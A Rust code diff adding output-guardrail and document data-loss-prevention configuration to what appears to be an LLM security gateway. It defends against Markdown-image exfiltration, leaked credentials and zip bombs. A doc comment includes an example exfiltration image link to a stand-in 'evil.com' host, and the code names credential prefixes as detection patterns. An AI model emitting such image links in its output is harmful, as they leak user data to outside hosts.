@@ -57,6 +57,8 @@ pub struct AegisConfig {
     pub alerts: AlertsConfig,
     #[serde(default)]
     pub ha: HaConfig,
+    #[serde(default)]
+    pub dlp: DlpConfig,
 }
 
 /// Tier-1 local neural semantic detector configuration (ONNX INT8 via `ort`, 0 MiB VRAM by default).
@@ -332,6 +334,147 @@ pub struct PolicyConfig {
     /// Per-department / per-team security policies, model allowlists, and daily FinOps token budgets.
     #[serde(default)]
     pub teams: BTreeMap<String, TeamPolicyConfig>,
+    /// Output Guardrails (anti Markdown image exfiltration + novel secret leak scrubbing).
+    #[serde(default)]
+    pub output_guard: OutputGuardConfig,
+}
+
+/// Action taken by Output Guardrails when a leak or Markdown exfiltration vector is detected in LLM output.
+#[derive(Debug, Clone, Copy, Serialize, Deserialize, PartialEq, Eq, Default)]
+#[serde(rename_all = "snake_case")]
+pub enum OutputGuardAction {
+    /// Neutralize the dangerous image/secret in-place while preserving the useful answer (default).
+    #[default]
+    Redact,
+    /// Hard-block the response (HTTP 403 / SSE error event).
+    Block,
+    /// Log & alert only without modifying output.
+    AuditOnly,
+}
+
+/// Output Guardrails configuration protecting against LLM-emitted Markdown exfiltration & novel secrets.
+#[derive(Debug, Clone, Serialize, Deserialize)]
+pub struct OutputGuardConfig {
+    #[serde(default = "default_true")]
+    pub enabled: bool,
+    /// Protect against `![alt](https://evil.com/px?data=...)` Markdown image exfiltration.
+    #[serde(default = "default_true")]
+    pub block_markdown_exfil: bool,
+    /// Action when Markdown image exfiltration is detected (`redact` | `block` | `audit_only`).
+    #[serde(default)]
+    pub markdown_exfil_action: OutputGuardAction,
+    /// Hostnames allowed inside Markdown images without triggering exfiltration guard.
+    #[serde(default)]
+    pub allowed_image_hosts: Vec<String>,
+    /// Scrub/block novel credentials (`AKIA`, `ghp_`, PEM, `sk-`, JWT, URI creds) emitted by the LLM
+    /// that were NOT sent by the user in the current session.
+    #[serde(default = "default_true")]
+    pub guard_novel_secrets: bool,
+    #[serde(default)]
+    pub novel_secret_action: OutputGuardAction,
+}
+
+impl Default for OutputGuardConfig {
+    fn default() -> Self {
+        Self {
+            enabled: true,
+            block_markdown_exfil: true,
+            markdown_exfil_action: OutputGuardAction::Redact,
+            allowed_image_hosts: Vec::new(),
+            guard_novel_secrets: true,
+            novel_secret_action: OutputGuardAction::Redact,
+        }
+    }
+}
+
+/// Document & Attachment DLP configuration (CSV, JSON, DOCX, XLSX, PPTX, PDF — pure Rust, 0 VRAM).
+#[derive(Debug, Clone, Serialize, Deserialize)]
+pub struct DlpConfig {
+    #[serde(default = "default_true")]
+    pub enabled: bool,
+    /// Maximum raw attachment size accepted for inspection (default 10 MiB).
+    #[serde(default = "default_dlp_max_doc_bytes")]
+    pub max_document_bytes: usize,
+    /// Maximum total uncompressed bytes across ZIP entries in DOCX/XLSX/PPTX (anti-Zip-Bomb, default 20 MiB).
+    #[serde(default = "default_dlp_max_uncompressed_bytes")]
+    pub max_uncompressed_bytes: usize,
+    /// Maximum allowed compression ratio before flagging a Zip-Bomb (default 100.0).
+    #[serde(default = "default_dlp_max_compression_ratio")]
+    pub max_compression_ratio: f64,
+    /// Maximum entries inside an OOXML ZIP archive (default 200).
+    #[serde(default = "default_dlp_max_zip_entries")]
+    pub max_zip_entries: usize,
+    /// Maximum PDF pages to inspect (default 200).
+    #[serde(default = "default_dlp_max_pdf_pages")]
+    pub max_pdf_pages: usize,
+    /// Maximum PII/entity hits allowed in a single uploaded document before triggering bulk exfiltration block (0 = unlimited).
+    #[serde(default = "default_dlp_max_entities")]
+    pub max_entities_per_document: usize,
+    /// Strictly block any uploaded document containing embedded secrets (PEM, AKIA, ghp_, sk-, JWT, URI creds).
+    #[serde(default = "default_true")]
+    pub block_embedded_secrets: bool,
+    /// Scan extracted document text with Tier-1 / anti-evasion for hidden XPIA and arm Untrusted IFC taint.
+    #[serde(default = "default_true")]
+    pub scan_documents_for_xpia: bool,
+    /// Whether to allow attachments whose text layer cannot be extracted (e.g., scanned image-only PDF or encrypted PDF).
+    /// Defaults to `None` -> `false` (fail-closed) in `profile = "production"`, `true` in `profile = "dev"`.
+    #[serde(default)]
+    pub allow_unreadable_attachments: Option<bool>,
+}
+
+fn default_dlp_max_doc_bytes() -> usize {
+    10 * 1024 * 1024
+}
+fn default_dlp_max_uncompressed_bytes() -> usize {
+    20 * 1024 * 1024
+}
+fn default_dlp_max_compression_ratio() -> f64 {
+    100.0
+}
+fn default_dlp_max_zip_entries() -> usize {
+    200
+}
+fn default_dlp_max_pdf_pages() -> usize {
+    200
+}
+fn default_dlp_max_entities() -> usize {
+    10
+}
+
+impl Default for DlpConfig {
+    fn default() -> Self {
+        Self {
+            enabled: true,
+            max_document_bytes: default_dlp_max_doc_bytes(),
+            max_uncompressed_bytes: default_dlp_max_uncompressed_bytes(),
+            max_compression_ratio: default_dlp_max_compression_ratio(),
+            max_zip_entries: default_dlp_max_zip_entries(),
+            max_pdf_pages: default_dlp_max_pdf_pages(),
+            max_entities_per_document: default_dlp_max_entities(),
+            block_embedded_secrets: true,
+            scan_documents_for_xpia: true,
+            allow_unreadable_attachments: None,
+        }
+    }
+}
+
+impl DlpConfig {
+    /// Effective fail-closed setting for unreadable attachments (false in Production unless explicitly overridden).
+    pub fn effective_allow_unreadable(&self, profile: ServerProfile) -> bool {
+        self.allow_unreadable_attachments
+            .unwrap_or(profile != ServerProfile::Production)
+    }
+}
+
+/// Optional per-team DLP policy overrides (e.g. for authorized security-audit / pentest teams).
+#[derive(Debug, Clone, Serialize, Deserialize, Default)]
+pub struct TeamDlpOverride {
+    #[serde(default)]
+    pub max_entities_per_document: Option<usize>,
+    #[serde(default)]
+    pub block_embedded_secrets: Option<bool>,
+    #[serde(default)]
+    pub allow_unreadable_attachments: Option<bool>,
 }
 
 /// Per-team policy overrides & FinOps daily token budget.
@@ -355,6 +498,9 @@ pub struct TeamPolicyConfig {
     /// Daily UTC token budget (`prompt + completion`). `None` or `Some(0)` = unlimited (still tracked for FinOps).
     #[serde(default)]
     pub daily_token_budget: Option<u64>,
+    /// Optional per-team document DLP overrides.
+    #[serde(default)]
+    pub dlp: Option<TeamDlpOverride>,
 }
 
 impl TeamPolicyConfig {
@@ -404,6 +550,7 @@ impl Default for PolicyConfig {
             max_sessions: default_max_policy_sessions(),
             tools: BTreeMap::new(),
             teams: BTreeMap::new(),
+            output_guard: OutputGuardConfig::default(),
         }
     }
 }
@@ -1164,6 +1311,7 @@ impl Default for AegisConfig {
             admin_auth: AdminAuthConfig::default(),
             alerts: AlertsConfig::default(),
             ha: HaConfig::default(),
+            dlp: DlpConfig::default(),
         }
     }
 }
